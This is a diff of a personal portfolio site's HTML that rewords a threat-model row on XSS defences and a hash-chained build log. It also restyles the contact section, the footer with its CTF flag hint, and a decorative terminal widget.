-            <tr><td class="mono">Elevation</td><td>XSS turns the page against its visitors</td><td>Strict CSP with no inline scripts. Page code renders with textContent. The only innerHTML is the sandbox above</td></tr>
+            <tr><td class="mono">Elevation of privilege</td><td>XSS turns the page against its visitors</td><td>Strict CSP with no inline scripts. Page code renders with textContent. The only innerHTML is the box above</td></tr>
           </tbody>
         </table>
-        <p class="small muted">Known residual risk: fonts load from Google Fonts (CSS and font files only, no scripts). Self-hosting them is on the to-do list.</p>
+        <p class="small muted">Known gap: fonts load from Google Fonts (stylesheets and font files only, no scripts). Self-hosting them is on the list.</p>
       </details>
     </div>
 
-    <div class="panel pcard pcard-wide" id="buildlog">
+    <div class="pcard pcard-wide" id="buildlog">
       <div class="pcard-head">
         <h3>Build log</h3>
-        <span class="mono small" id="bl-status" role="status">verifying…</span>
+        <span class="mono small" id="bl-status" role="status">verifying</span>
       </div>
-      <p class="small">Every update to this site is appended to a SHA-256 hash chain in the same format as PolicyGuard's audit log. Your browser re-verifies it on every visit.</p>
+      <p class="small">Every update to this site is appended to a SHA-256 hash chain, in the same format as PolicyGuard's audit log. Your browser re-verifies the chain on each visit.</p>
       <ol class="bl mono" id="bl-list"></ol>
     </div>
   </div>
@@ -774,39 +726,35 @@ openssl pkeyutl -verify -pubin -inkey signing-key.pem \
 
 <!-- ============ CONTACT ============ -->
 <section class="section" id="contact">
-  <div class="panel contact reveal">
-    <p class="eyebrow mono">06 · Contact</p>
-    <h2>Get in touch</h2>
-    <button class="sudo mono" type="button" data-action="sudo-hire"><span class="gold">recruiter</span>@portfolio:~$ sudo hire kunal<span class="caret" aria-hidden="true"></span></button>
-    <ul class="contact-links">
-      <li><a class="btn btn-gold" href="mailto:kunal461yawatkar@gmail.com">kunal461yawatkar@gmail.com</a></li>
-      <li><a class="btn" href="https://www.linkedin.com/in/kunal-yawatkar-7465a9329/" target="_blank" rel="noopener noreferrer">LinkedIn ↗</a></li>
-      <li><a class="btn" href="https://github.com/46kunal" target="_blank" rel="noopener noreferrer">GitHub ↗</a></li>
-      <li><a class="btn" href="cv/Kunal_Yawatkar_CV.pdf" download>CV (signed PDF)</a></li>
-    </ul>
-    <p class="mono small muted">Found a security issue with this site? See <a href=".well-known/security.txt">/.well-known/security.txt</a>.</p>
+  <div class="contact">
+    <h2>Contact</h2>
+    <dl class="contact-list">
+      <dt>Email</dt><dd><a href="mailto:kunal461yawatkar@gmail.com">kunal461yawatkar@gmail.com</a></dd>
+      <dt>LinkedIn</dt><dd><a href="https://www.linkedin.com/in/kunal-yawatkar-7465a9329/" target="_blank" rel="noopener noreferrer">kunal-yawatkar</a></dd>
+      <dt>GitHub</dt><dd><a href="https://github.com/46kunal" target="_blank" rel="noopener noreferrer">46kunal</a></dd>
+      <dt>CV</dt><dd><a href="cv/Kunal_Yawatkar_CV.pdf" download>Kunal_Yawatkar_CV.pdf</a>, signed</dd>
+    </dl>
+    <p class="small muted">In the terminal, <button class="linkish mono" type="button" data-action="sudo-hire">sudo hire kunal</button> brings you back here. Security issue with this site? See <a href=".well-known/security.txt">security.txt</a>.</p>
   </div>
 </section>
 </main>
 
 <footer class="footer mono">
-  <p>Hand-built with HTML, CSS and vanilla JS. No frameworks, trackers or cookies.</p>
-  <p>CV signing key <code class="fp" data-fp>…</code></p>
-  <p class="ctf-hint">🏴 There's a flag hidden on this site, in three parts. Start where the crawlers start.</p>
-  <p class="muted">© 2026 Kunal Yawatkar</p>
+  <p>HTML, CSS and plain JavaScript. No frameworks, trackers or cookies.</p>
+  <p>CV signing key <code class="fp" data-fp>-</code></p>
+  <p>There's a flag hidden on this site, in three parts. Start where the crawlers start.</p>
 </footer>
 
 <!-- ============ TERMINAL ============ -->
 <div class="term-wrap" id="term" hidden>
   <div class="term" role="dialog" aria-modal="true" aria-labelledby="term-title">
     <header class="term-bar mono">
-      <span class="term-dots" aria-hidden="true"><i></i><i></i><i></i></span>
       <span id="term-title">kunal@portfolio: ~</span>
-      <button type="button" class="term-x" id="term-close" aria-label="Close terminal">esc ✕</button>
+      <button type="button" class="term-x" id="term-close" aria-label="Close terminal"><kbd>esc</kbd></button>
     </header>
     <div class="term-out mono" id="term-out" aria-live="polite"></div>
     <form class="term-in mono" id="term-form" autocomplete="off">
-      <label for="term-input" class="term-ps1"><span class="gold">visitor</span>@portfolio:~$</label>
+      <label for="term-input" class="term-ps1">visitor@portfolio:~$</label>
       <input id="term-input" type="text" spellcheck="false" autocapitalize="off" autocomplete="off" aria-label="Terminal command">
     </form>
   </div>
